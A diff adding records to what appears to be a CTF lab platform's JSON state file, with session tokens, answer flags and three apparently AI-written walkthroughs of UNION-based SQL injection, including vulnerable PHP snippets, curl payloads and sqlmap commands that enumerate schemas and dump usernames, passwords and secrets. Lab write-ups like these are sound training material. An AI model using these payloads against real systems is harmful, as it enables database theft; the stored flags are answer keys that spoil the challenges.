@@ -2712,5 +2712,261 @@
         "web_service": 3002
       }
     }
+  },
+  "lab_3aefb732": {
+    "lab_id": "lab_3aefb732",
+    "user_id": "user_aaef18fba7cb",
+    "session_token": "8308d7c8-bf62-4e5a-84fc-6e0d77e7da84",
+    "created_at": "2026-05-04T10:26:18.651445",
+    "expires_at": "2026-05-04T12:26:18.651427",
+    "service_urls": {
+      "app": "http://localhost:3000"
+    },
+    "par_time": 96.84,
+    "lab_dir": "workspace/lab_3aefb732",
+    "status": "active",
+    "challenge": {
+      "title": "Custom Lab",
+      "description": null,
+      "category": "web",
+      "difficulty": "medium",
+      "flag": "CTF{FILEACCE_9CD60D6D}",
+      "ports": {
+        "web_service": 3000
+      }
+    }
+  },
+  "lab_835cdc7e": {
+    "lab_id": "lab_835cdc7e",
+    "user_id": "user_0e00ed973613",
+    "session_token": "f3498d78-3f24-48f4-8d7d-4cc8e3c7e50a",
+    "created_at": "2026-05-04T10:58:42.594333",
+    "expires_at": "2026-05-04T12:58:42.594316",
+    "service_urls": {
+      "app": "http://localhost:3000"
+    },
+    "par_time": 325.5,
+    "lab_dir": "workspace/lab_835cdc7e",
+    "status": "active",
+    "challenge": {
+      "title": "Custom Lab",
+      "description": null,
+      "category": "web",
+      "difficulty": "medium",
+      "flag": "CTF{INJECTIO_E81CFFEB}",
+      "ports": {
+        "web_service": 3000
+      }
+    }
+  },
+  "lab_a20e3155": {
+    "lab_id": "lab_a20e3155",
+    "user_id": "user_0e00ed973613",
+    "session_token": "0a438007-6d14-4427-8328-6856738a034b",
+    "created_at": "2026-05-04T16:24:28.387327",
+    "expires_at": "2026-05-04T18:24:28.387311",
+    "service_urls": {
+      "app": "http://localhost:3000"
+    },
+    "par_time": 153.84,
+    "lab_dir": "workspace/lab_a20e3155",
+    "status": "active",
+    "challenge": {
+      "title": "Custom Lab",
+      "description": null,
+      "category": "web",
+      "difficulty": "medium",
+      "flag": "CTF{INJECTIO_C807A4F3}",
+      "ports": {
+        "web_service": 3000
+      }
+    }
+  },
+  "lab_0c533117": {
+    "lab_id": "lab_0c533117",
+    "user_id": "user_aaef18fba7cb",
+    "session_token": "85d861d9-17c5-4b6e-b395-1610bb5b668d",
+    "created_at": "2026-05-04T16:33:08.796208",
+    "expires_at": "2026-05-04T18:33:08.796191",
+    "service_urls": {
+      "app": "http://localhost:3000"
+    },
+    "par_time": 124.09,
+    "lab_dir": "workspace/lab_0c533117",
+    "status": "active",
+    "challenge": {
+      "title": "Custom Lab",
+      "description": null,
+      "category": "web",
+      "difficulty": "medium",
+      "flag": "CTF{INJECTIO_044BD603}",
+      "ports": {
+        "web_service": 3000
+      }
+    }
+  },
+  "lab_acd62c03": {
+    "lab_id": "lab_acd62c03",
+    "user_id": "user_14dd4a932fe3",
+    "session_token": "c95ec4a8-9b54-4dda-93e7-1478d1073dcf",
+    "created_at": "2026-05-04T16:43:38.506856",
+    "expires_at": "2026-05-04T18:43:38.506840",
+    "service_urls": {
+      "app": "http://localhost:3000"
+    },
+    "par_time": 184.74,
+    "lab_dir": "workspace/lab_acd62c03",
+    "status": "active",
+    "challenge": {
+      "title": "Custom Lab",
+      "description": null,
+      "category": "web",
+      "difficulty": "medium",
+      "flag": "CTF{INJECTIO_6E17BD9A}",
+      "ports": {
+        "web_service": 3000
+      }
+    }
+  },
+  "lab_c10c2c73": {
+    "lab_id": "lab_c10c2c73",
+    "user_id": "user_04fb8e228f3a",
+    "session_token": "5d664f7c-2627-4ae5-a891-ae8fa9080b6e",
+    "created_at": "2026-05-05T01:44:34.171909",
+    "expires_at": "2026-05-05T03:44:34.171893",
+    "service_urls": {
+      "app": "http://localhost:3001"
+    },
+    "par_time": 97.06,
+    "lab_dir": "workspace/lab_c10c2c73",
+    "status": "active",
+    "challenge": {
+      "title": "Custom Lab",
+      "description": null,
+      "category": "web",
+      "difficulty": "medium",
+      "flag": "CTF{INJECTIO_31C2749E}",
+      "ports": {
+        "web_service": 3001
+      }
+    }
+  },
+  "lab_7ddcc06d": {
+    "lab_id": "lab_7ddcc06d",
+    "user_id": "user_04fb8e228f3a",
+    "session_token": "58dbc33b-e99d-4cf4-a8b9-2a4fc889b615",
+    "created_at": "2026-05-05T01:48:38.818394",
+    "expires_at": "2026-05-05T03:48:38.818376",
+    "service_urls": {
+      "app": "http://localhost:3002"
+    },
+    "par_time": 63.44,
+    "lab_dir": "workspace/lab_7ddcc06d",
+    "status": "active",
+    "challenge": {
+      "title": "Custom Lab",
+      "description": null,
+      "category": "web",
+      "difficulty": "medium",
+      "flag": "CTF{INJECTIO_C92B6653}",
+      "ports": {
+        "web_service": 3002
+      }
+    }
+  },
+  "lab_c9b1eb63": {
+    "lab_id": "lab_c9b1eb63",
+    "user_id": "user_04fb8e228f3a",
+    "session_token": "7bae0991-dfca-4ba6-aa38-40c46e4b093c",
+    "created_at": "2026-05-05T01:52:19.789583",
+    "expires_at": "2026-05-05T03:52:19.789568",
+    "service_urls": {
+      "app": "http://localhost:3002"
+    },
+    "par_time": 81.58,
+    "lab_dir": "workspace/lab_c9b1eb63",
+    "status": "active",
+    "challenge": {
+      "title": "Custom Lab",
+      "description": null,
+      "category": "web",
+      "difficulty": "medium",
+      "flag": "CTF{INJECTIO_D95D05AB}",
+      "ports": {
+        "web_service": 3002
+      }
+    }
+  },
+  "lab_5788f968": {
+    "lab_id": "lab_5788f968",
+    "user_id": "user_0e00ed973613",
+    "session_token": "883fee3f-e996-4fa4-bf7d-320b342209d9",
+    "created_at": "2026-05-05T06:32:51.652322",
+    "expires_at": "2026-05-05T08:32:51.652305",
+    "service_urls": {
+      "app": "http://localhost:3002"
+    },
+    "par_time": 159.8,
+    "lab_dir": "workspace/lab_5788f968",
+    "status": "active",
+    "writeup_md": "## Overview\n\nThis lab is a classic **UNION-based SQL Injection** in a PHP + MySQL app.\n\nThe vulnerable pattern is:\n\n```php\n$id = $_GET['id'];\n$sql = \"SELECT id, username, email FROM users WHERE id = $id\";\n```\n\nBecause `id` is concatenated directly into SQL, you can inject additional SQL like `UNION SELECT ...` to read other tables (e.g., `admin`) and extract sensitive data (including the flag, shown as `CTFWITHAI{...}`).\n\n---\n\n## Reconnaissance\n\nStart by interacting with the endpoint normally and then with test payloads.\n\n### 1) Baseline request\n\n```bash\ncurl -i \"http://TARGET/profile.php?id=1\"\n```\n\nYou should see a normal user record (id, username, email).\n\n### 2) Test for SQL injection behavior\n\nTry a quote-based break:\n\n```bash\ncurl -i \"http://TARGET/profile.php?id=1'\"\n```\n\nIf vulnerable, you may get a SQL error (or a changed response).  \nThen test boolean behavior:\n\n```bash\ncurl -i \"http://TARGET/profile.php?id=1 AND 1=1\"\ncurl -i \"http://TARGET/profile.php?id=1 AND 1=2\"\n```\n\nIf responses differ, input is affecting SQL logic.\n\n### 3) Confirm UNION injection is possible\n\n```bash\ncurl -i \"http://TARGET/profile.php?id=-1 UNION SELECT 1,2,3-- -\"\n```\n\nWhy `-1`? It avoids matching a real user row, so only UNION results appear.\n\n---\n\n## Identifying the Vulnerability\n\nTo use UNION successfully, column counts and compatible types must match.\n\n### 1) Find column count\n\nThe original query selects 3 columns (`id, username, email`), but verify anyway:\n\n```bash\ncurl -i \"http://TARGET/profile.php?id=1 ORDER BY 1-- -\"\ncurl -i \"http://TARGET/profile.php?id=1 ORDER BY 2-- -\"\ncurl -i \"http://TARGET/profile.php?id=1 ORDER BY 3-- -\"\ncurl -i \"http://TARGET/profile.php?id=1 ORDER BY 4-- -\"\n```\n\nIf `ORDER BY 4` errors, there are 3 columns.\n\n### 2) Find reflected columns\n\n```bash\ncurl -s \"http://TARGET/profile.php?id=-1 UNION SELECT 1,2,3-- -\"\n```\n\nCheck where `1`, `2`, `3` appear in the page output.  \nThose positions are where you can place extracted data strings.\n\n### 3) Enumerate schema (if needed)\n\nIf table/column names are unknown, use `information_schema`:\n\n```bash\ncurl -s \"http://TARGET/profile.php?id=-1 UNION SELECT 1,table_name,3 FROM information_schema.tables WHERE table_schema=database()-- -\"\n```\n\nThen enumerate columns for `admin`:\n\n```bash\ncurl -s \"http://TARGET/profile.php?id=-1 UNION SELECT 1,column_name,3 FROM information_schema.columns WHERE table_name='admin'-- -\"\n```\n\n---\n\n## Exploitation\n\nGiven lab context, target is `admin` table (likely `username`, `password`), with flag stored there.\n\n### 1) Pull admin data directly\n\n```bash\ncurl -s \"http://TARGET/profile.php?id=-1 UNION SELECT 1,username,password FROM admin-- -\"\n```\n\nIf output renders properly, you\u2019ll see admin credentials/secret data.\n\n### 2) If flag is in another column\n\nTry alternative columns discovered from `information_schema.columns`, for example:\n\n```bash\ncurl -s \"http://TARGET/profile.php?id=-1 UNION SELECT 1,username,flag FROM admin-- -\"\n```\n\nor concatenate multiple fields:\n\n```bash\ncurl -s \"http://TARGET/profile.php?id=-1 UNION SELECT 1,concat(username,':',password),3 FROM admin-- -\"\n```\n\n### 3) Capture result\n\nOnce displayed, record it as:\n\n```text\nCTFWITHAI{...}\n```\n\n(Do not submit real value here in notes/walkthroughs.)\n\n---\n\n## Tools & Commands\n\n### Manual testing with curl\n\n```bash\n# Baseline\ncurl -i \"http://TARGET/profile.php?id=1\"\n\n# Error/logic checks\ncurl -i \"http://TARGET/profile.php?id=1'\"\ncurl -i \"http://TARGET/profile.php?id=1 AND 1=1\"\ncurl -i \"http://TARGET/profile.php?id=1 AND 1=2\"\n\n# Column count\ncurl -i \"http://TARGET/profile.php?id=1 ORDER BY 1-- -\"\ncurl -i \"http://TARGET/profile.php?id=1 ORDER BY 2-- -\"\ncurl -i \"http://TARGET/profile.php?id=1 ORDER BY 3-- -\"\ncurl -i \"http://TARGET/profile.php?id=1 ORDER BY 4-- -\"\n\n# UNION probe\ncurl -s \"http://TARGET/profile.php?id=-1 UNION SELECT 1,2,3-- -\"\n\n# Schema enum\ncurl -s \"http://TARGET/profile.php?id=-1 UNION SELECT 1,table_name,3 FROM information_schema.tables WHERE table_schema=database()-- -\"\ncurl -s \"http://TARGET/profile.php?id=-1 UNION SELECT 1,column_name,3 FROM information_schema.columns WHERE table_name='admin'-- -\"\n\n# Data extraction\ncurl -s \"http://TARGET/profile.php?id=-1 UNION SELECT 1,username,password FROM admin-- -\"\n```\n\n### Optional: sqlmap (faster automation)\n\n```bash\nsqlmap -u \"http://TARGET/profile.php?id=1\" --dbms=mysql --batch --risk=3 --level=5\nsqlmap -u \"http://TARGET/profile.php?id=1\" -D <db_name> --tables --batch\nsqlmap -u \"http://TARGET/profile.php?id=1\" -D <db_name> -T admin --columns --batch\nsqlmap -u \"http://TARGET/profile.php?id=1\" -D <db_name> -T admin -C username,password --dump --batch\n```\n\n---\n\n## What to Look For\n\n- **Different responses** between true/false conditions (`AND 1=1` vs `AND 1=2`)\n- SQL errors after malformed input (`'`)  \n- `ORDER BY` failure at `4` \u2192 confirms **3 columns**\n- Visible injected markers (`1,2,3`) in page output\n- Successful UNION output from `admin` table\n- Final secret/flag displayed in HTTP response as `CTFWITHAI{...}`\n\nIf one payload fails, adjust spacing/comments for MySQL parsing:\n- `-- -` (note trailing space)\n- Try URL encoding spaces as `%20`\n- Use `-1` as base id to suppress original row and cleanly view UNION result.",
+    "challenge": {
+      "title": "Custom Lab",
+      "description": null,
+      "category": "web",
+      "difficulty": "medium",
+      "flag": "CTF{INJECTIO_1D926D59}",
+      "ports": {
+        "web_service": 3002
+      }
+    }
+  },
+  "lab_6a0d0541": {
+    "lab_id": "lab_6a0d0541",
+    "user_id": "user_0e00ed973613",
+    "session_token": "aad3542a-187c-4c5e-bb57-d68f49d51141",
+    "created_at": "2026-05-05T06:58:28.104209",
+    "expires_at": "2026-05-05T08:58:28.104192",
+    "service_urls": {
+      "app": "http://localhost:3002"
+    },
+    "par_time": 145.13,
+    "lab_dir": "workspace/lab_6a0d0541",
+    "status": "active",
+    "writeup_md": "## Overview\n\nThis lab is a classic **UNION-based SQL injection** in a PHP + MySQL app.  \nThe vulnerable pattern is:\n\n```php\n$id = $_GET['id'];\n$sql = \"SELECT * FROM products WHERE id = $id\";\n```\n\nBecause `id` is concatenated directly, you can inject SQL and make MySQL return data from other tables (like `users` or `secrets`).\n\nYour goal is to:\n\n1. Confirm the `id` parameter is injectable.\n2. Find how many columns the original query returns.\n3. Use `UNION SELECT` with matching column count.\n4. Enumerate tables/columns.\n5. Read the flag from `secrets` (display as `CTFWITHAI{...}`).\n\n---\n\n## Reconnaissance\n\nStart by probing normal behavior and error behavior.\n\n```bash\n# Replace with actual lab URL\nBASE=\"http://TARGET/product.php\"\n\n# Normal request\ncurl -i \"$BASE?id=1\"\n\n# Invalid ID\ncurl -i \"$BASE?id=9999\"\n\n# SQL syntax test\ncurl -i \"$BASE?id=1'\"\n```\n\n### Why this works\n- A trailing `'` often breaks SQL syntax if input is unsafely concatenated.\n- If you see SQL error output (or changed behavior), injection is likely.\n\nNow test boolean behavior:\n\n```bash\ncurl -s \"$BASE?id=1 AND 1=1\"\ncurl -s \"$BASE?id=1 AND 1=2\"\n```\n\nIf responses differ, you likely control SQL logic.\n\n---\n\n## Identifying the Vulnerability\n\nFor UNION injection, first determine column count.\n\n### Method 1: `ORDER BY`\nTry increasing indexes until failure:\n\n```bash\ncurl -i \"$BASE?id=1 ORDER BY 1-- -\"\ncurl -i \"$BASE?id=1 ORDER BY 2-- -\"\ncurl -i \"$BASE?id=1 ORDER BY 3-- -\"\ncurl -i \"$BASE?id=1 ORDER BY 4-- -\"\ncurl -i \"$BASE?id=1 ORDER BY 5-- -\"\n```\n\nWhen it errors, previous number is the column count.\n\n### Method 2: UNION NULL probing\nIf ORDER BY isn\u2019t clear:\n\n```bash\ncurl -i \"$BASE?id=-1 UNION SELECT NULL-- -\"\ncurl -i \"$BASE?id=-1 UNION SELECT NULL,NULL-- -\"\ncurl -i \"$BASE?id=-1 UNION SELECT NULL,NULL,NULL-- -\"\ncurl -i \"$BASE?id=-1 UNION SELECT NULL,NULL,NULL,NULL-- -\"\n```\n\nThe query that succeeds indicates correct count.\n\n### Find reflected columns\nUse marker values:\n\n```bash\ncurl -s \"$BASE?id=-1 UNION SELECT 111,222,333-- -\"\n```\n\nWhichever numbers appear in page output are columns you can use to display extracted data.\n\n---\n\n## Exploitation\n\nAssume you found **3 columns** and columns 2/3 are reflected (adjust to your real result).\n\n### 1) Enumerate database name (optional)\n\n```bash\ncurl -s \"$BASE?id=-1 UNION SELECT 1,database(),3-- -\"\n```\n\n### 2) Enumerate tables\n\n```bash\ncurl -s \"$BASE?id=-1 UNION SELECT 1,table_name,3 FROM information_schema.tables WHERE table_schema=database()-- -\"\n```\n\nLook for interesting tables like:\n- `users`\n- `secrets`\n\n### 3) Enumerate columns in `secrets`\n\n```bash\ncurl -s \"$BASE?id=-1 UNION SELECT 1,column_name,3 FROM information_schema.columns WHERE table_name='secrets'-- -\"\n```\n\nYou\u2019re looking for likely column names such as:\n- `flag`\n- `secret`\n- `value`\n- etc.\n\n### 4) Extract data from `secrets`\n\nIf the column is `flag`:\n\n```bash\ncurl -s \"$BASE?id=-1 UNION SELECT 1,flag,3 FROM secrets-- -\"\n```\n\nIf multiple useful columns exist:\n\n```bash\ncurl -s \"$BASE?id=-1 UNION SELECT 1,concat_ws(':',id,flag),3 FROM secrets-- -\"\n```\n\nYou should see the flag value in HTTP response.  \nFor writeups/submission, record it as:\n\n```text\nCTFWITHAI{...}\n```\n\n### 5) Optional: extract users too\n\n```bash\ncurl -s \"$BASE?id=-1 UNION SELECT 1,concat(username,':',password),3 FROM users-- -\"\n```\n\n---\n\n## Tools & Commands\n\nUse these practical tools:\n\n### Browser\nManual testing in URL bar:\n```text\nhttp://TARGET/product.php?id=1\nhttp://TARGET/product.php?id=1'\nhttp://TARGET/product.php?id=-1 UNION SELECT 1,2,3-- -\n```\n\n### curl\nBest for reproducible requests:\n\n```bash\ncurl -i \"http://TARGET/product.php?id=1\"\ncurl -s \"http://TARGET/product.php?id=1 ORDER BY 3-- -\"\ncurl -s \"http://TARGET/product.php?id=-1 UNION SELECT 1,table_name,3 FROM information_schema.tables WHERE table_schema=database()-- -\"\n```\n\n### SQLMap (optional accelerator)\nIf allowed in your lab:\n\n```bash\nsqlmap -u \"http://TARGET/product.php?id=1\" --dbs --batch\nsqlmap -u \"http://TARGET/product.php?id=1\" -D <db_name> --tables --batch\nsqlmap -u \"http://TARGET/product.php?id=1\" -D <db_name> -T secrets --columns --batch\nsqlmap -u \"http://TARGET/product.php?id=1\" -D <db_name> -T secrets -C flag --dump --batch\n```\n\n---\n\n## What to Look For\n\n- **Injection indicators**\n  - SQL errors after `'`\n  - Response differences for `AND 1=1` vs `AND 1=2`\n- **Correct UNION shape**\n  - Must match original query\u2019s column count\n  - Data types should be compatible (`NULL` helps probing)\n- **Visible output columns**\n  - Only reflected columns can show extracted data\n- **Schema enumeration clues**\n  - `information_schema.tables` and `.columns` results\n  - Table named `secrets` is the key target\n- **Final proof**\n  - Response includes flag-like value; report as `CTFWITHAI{...}`\n\nIf you want, I can also give you a **decision-tree troubleshooting flow** (e.g., \u201cif ORDER BY fails, try quote-less payloads / numeric-only payloads / comment variants like `#`\u201d).",
+    "challenge": {
+      "title": "Custom Lab",
+      "description": null,
+      "category": "web",
+      "difficulty": "medium",
+      "flag": "CTF{INJECTIO_A6CC6113}",
+      "ports": {
+        "web_service": 3002
+      }
+    }
+  },
+  "lab_911a459c": {
+    "lab_id": "lab_911a459c",
+    "user_id": "user_0e00ed973613",
+    "session_token": "34185c49-8836-4fa4-8ed0-65039347cfe2",
+    "created_at": "2026-05-05T07:15:13.638316",
+    "expires_at": "2026-05-05T09:15:13.638299",
+    "service_urls": {
+      "app": "http://localhost:3002"
+    },
+    "par_time": 143.46,
+    "lab_dir": "workspace/lab_911a459c",
+    "status": "active",
+    "writeup_md": "## Overview\n\nThis lab is a classic **UNION-based SQL injection** in a PHP search feature.\n\nThe vulnerable pattern is:\n\n```php\n$query = \"SELECT id, name, price FROM products WHERE name LIKE '%\" . $_GET['q'] . \"%'\";\n```\n\nBecause user input (`q`) is concatenated directly into SQL, you can break out of the string and append your own query with `UNION SELECT` to read data from other tables (like `users`), including the flag.\n\n---\n\n## Reconnaissance\n\n1. Open the search page in a browser:\n   ```\n   /search.php?q=test\n   ```\n\n2. Intercept requests with Burp Suite (optional but recommended), or use `curl`:\n   ```bash\n   curl \"http://TARGET/search.php?q=test\"\n   ```\n\n3. Confirm parameter behavior by testing special characters:\n   ```bash\n   curl \"http://TARGET/search.php?q='\"\n   curl \"http://TARGET/search.php?q=test%27\"\n   ```\n\n4. Look for SQL error clues in response:\n   - `You have an error in your SQL syntax`\n   - Broken/empty result rendering after `'`\n   - Response changes when adding SQL-like payloads\n\nWhy: this verifies the `q` parameter is likely reaching SQL unsafely.\n\n---\n\n## Identifying the Vulnerability\n\n### 1) Confirm injection with boolean tests\n\nTry true/false conditions:\n\n```bash\ncurl \"http://TARGET/search.php?q=test%27%20AND%201=1--%20\"\ncurl \"http://TARGET/search.php?q=test%27%20AND%201=2--%20\"\n```\n\nIf the page output differs significantly, input is being interpreted as SQL.\n\n---\n\n### 2) Find number of columns\n\n`UNION SELECT` must match original query column count. Use `ORDER BY` probing:\n\n```bash\ncurl \"http://TARGET/search.php?q=test%27%20ORDER%20BY%201--%20\"\ncurl \"http://TARGET/search.php?q=test%27%20ORDER%20BY%202--%20\"\ncurl \"http://TARGET/search.php?q=test%27%20ORDER%20BY%203--%20\"\ncurl \"http://TARGET/search.php?q=test%27%20ORDER%20BY%204--%20\"\n```\n\nGiven the lab query (`id, name, price`), expect `3` columns; `ORDER BY 4` should fail.\n\n---\n\n### 3) Confirm UNION works and identify reflected columns\n\nInject marker values:\n\n```bash\ncurl \"http://TARGET/search.php?q=test%27%20UNION%20SELECT%201,2,3--%20\"\n```\n\nIf rendered, note which positions appear in HTML (often name/price fields are visible).  \nYou need at least one visible string-capable column for extracting text like username/password/flag.\n\n---\n\n## Exploitation\n\nNow pivot from `products` to `users`.\n\n### 1) Dump `users` table directly\n\nSince lab context says `users(id, username, password)` exists:\n\n```bash\ncurl \"http://TARGET/search.php?q=test%27%20UNION%20SELECT%20id,username,password%20FROM%20users--%20\"\n```\n\nURL-encoded equivalent:\n\n```bash\ncurl \"http://TARGET/search.php?q=test%27%20UNION%20SELECT%20id%2Cusername%2Cpassword%20FROM%20users--%20\"\n```\n\nYou should see rows from `users` rendered in the product results area.\n\n---\n\n### 2) If output formatting hides fields, concatenate\n\nUse `CONCAT` to force all sensitive data into one visible column:\n\n```bash\ncurl \"http://TARGET/search.php?q=test%27%20UNION%20SELECT%201,CONCAT(username,0x3a,password),3%20FROM%20users--%20\"\n```\n\n`0x3a` is `:` separator.\n\n---\n\n### 3) Locate the flag value\n\nLook through returned `username/password` content for flag format.  \nWhen found, submit it in platform format, but in notes/writeup keep it redacted as:\n\n```text\nCTFWITHAI{...}\n```\n\n---\n\n## Tools & Commands\n\n### Browser\n- Manual testing with query strings:\n  ```\n  http://TARGET/search.php?q=test\n  ```\n\n### curl\n```bash\n# Baseline\ncurl \"http://TARGET/search.php?q=test\"\n\n# Quote test\ncurl \"http://TARGET/search.php?q=%27\"\n\n# Boolean tests\ncurl \"http://TARGET/search.php?q=test%27%20AND%201=1--%20\"\ncurl \"http://TARGET/search.php?q=test%27%20AND%201=2--%20\"\n\n# Column count\ncurl \"http://TARGET/search.php?q=test%27%20ORDER%20BY%201--%20\"\ncurl \"http://TARGET/search.php?q=test%27%20ORDER%20BY%202--%20\"\ncurl \"http://TARGET/search.php?q=test%27%20ORDER%20BY%203--%20\"\ncurl \"http://TARGET/search.php?q=test%27%20ORDER%20BY%204--%20\"\n\n# UNION probe\ncurl \"http://TARGET/search.php?q=test%27%20UNION%20SELECT%201,2,3--%20\"\n\n# Data extraction\ncurl \"http://TARGET/search.php?q=test%27%20UNION%20SELECT%20id,username,password%20FROM%20users--%20\"\n\n# Concatenated extraction\ncurl \"http://TARGET/search.php?q=test%27%20UNION%20SELECT%201,CONCAT(username,0x3a,password),3%20FROM%20users--%20\"\n```\n\n### Burp Suite (optional)\n- Intercept `GET /search.php?q=...`\n- Send to Repeater\n- Iterate payloads quickly and compare responses side-by-side\n\n### sqlmap (optional verification)\n```bash\nsqlmap -u \"http://TARGET/search.php?q=test\" -p q --dbms=mysql --technique=U --dump\n```\n\n---\n\n## What to Look For\n\n- **SQL error after `'`** \u2192 strong injection indicator.\n- **Different output for `AND 1=1` vs `AND 1=2`** \u2192 query logic manipulation confirmed.\n- **`ORDER BY` breaks at column 4** \u2192 original query has 3 columns.\n- **`UNION SELECT 1,2,3` shows markers** \u2192 UNION injection is viable.\n- **`UNION SELECT id,username,password FROM users` returns rows** \u2192 sensitive data exposure.\n- A row/value containing the challenge flag format; record as:\n  - `CTFWITHAI{...}`\n\nIf one payload fails, adjust spacing/comments:\n- `-- ` (note trailing space)\n- `#` comment (if MySQL config allows)\n- URL-encode special chars consistently.",
+    "challenge": {
+      "title": "Custom Lab",
+      "description": null,
+      "category": "web",
+      "difficulty": "medium",
+      "flag": "CTF{INJECTIO_6EA8C724}",
+      "ports": {
+        "web_service": 3002
+      }
+    }
   }
 }
